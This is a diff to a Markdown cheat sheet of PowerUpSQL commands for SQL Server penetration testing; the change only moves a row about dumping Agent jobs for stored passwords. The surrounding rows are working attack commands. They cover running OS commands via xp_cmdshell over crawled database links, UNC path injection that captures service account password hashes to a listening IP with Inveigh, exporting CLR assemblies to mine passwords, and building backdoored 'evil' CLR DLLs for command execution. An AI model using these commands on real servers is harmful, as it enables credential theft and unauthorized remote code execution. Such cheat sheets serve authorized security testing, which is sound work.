@@ -34,6 +34,7 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 |Crawl database links and execute query|`Import-Module C:\PowerUpSQL-master\scripts\Get-SqlServerLinkCrawl.ps1` <br> `Get-SQLCrawl -instance "SQLSERVER1\Instance1" -Query "select name from master..sysdatabases"`
 |Crawl database links and execute OS command|`Import-Module C:\PowerUpSQL-master\scripts\Get-SqlServerLinkCrawl.ps1` <br> `Get-SQLCrawl -instance "SQLSERVER1\Instance1" -Query "exec master..xp_cmdshell 'whoami'"`
 |UNC path injection |`Import-Module C:\PowerUpSQL-master\PowerUpSQL.psd1` <br> `Import-Module C:\PowerUpSQL-master\Scripts\Pending\Get-SQLServiceAccountPwHashes.ps1` <br> `Import-Module C:\PowerUpSQL-master\Scripts\3rdparty\Inveigh.ps1` <br> `Get-SQLServiceAccountPwHashes -Verbose -TimeOut 2 -CaptureIp 10.1.1.1`
+|Dump contents of Agent jobs. Often contain passwords. Verbose output includes job summary data.|`$Results = Get-SQLAgentJob -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' ` <br>or<br>`$Results = Get-SQLInstanceDomain -Verbose \| Get-SQLAgentJob -Verbose -Username sa -Password 'P@ssword!'`<br>`$Results \| Out-GridView`
 
 ## SQL Server Data Targeting Cheats
 |Description|Command|
@@ -52,4 +53,3 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 |Export all custom CLR assemblies to DLLs. They can be decompiled offline, and often contain passwords. Also, they can be backdoored without too much effort.|`$Results = Get-SQLStoredProcedureCLR -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' -ExportFolder c:\temp` <br>`$Results \| Out-GridView`
 |Create a SQL command that can be used to import an existing (or backdoored) CLR assembly.|`Create-SQLFileCLRDll -Verbose -SourceDllPath c:\temp\evil.dll`
 |Create a DLL and SQL command that can be used to import a CLR assembly to execute OS commands.| `Create-SQLFileCLRDll -Verbose -ProcedureName runcmd -OutDir c:\temp -OutFile evil`
-|Dump contents of Agent jobs. Often contain passwords. Verbose output includes job summary data.|`$Results = Get-SQLAgentJob -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' ` <br>or<br>`$Results = Get-SQLInstanceDomain -Verbose \| Get-SQLAgentJob -Verbose -Username sa -Password 'P@ssword!'`<br>`$Results \| Out-GridView`
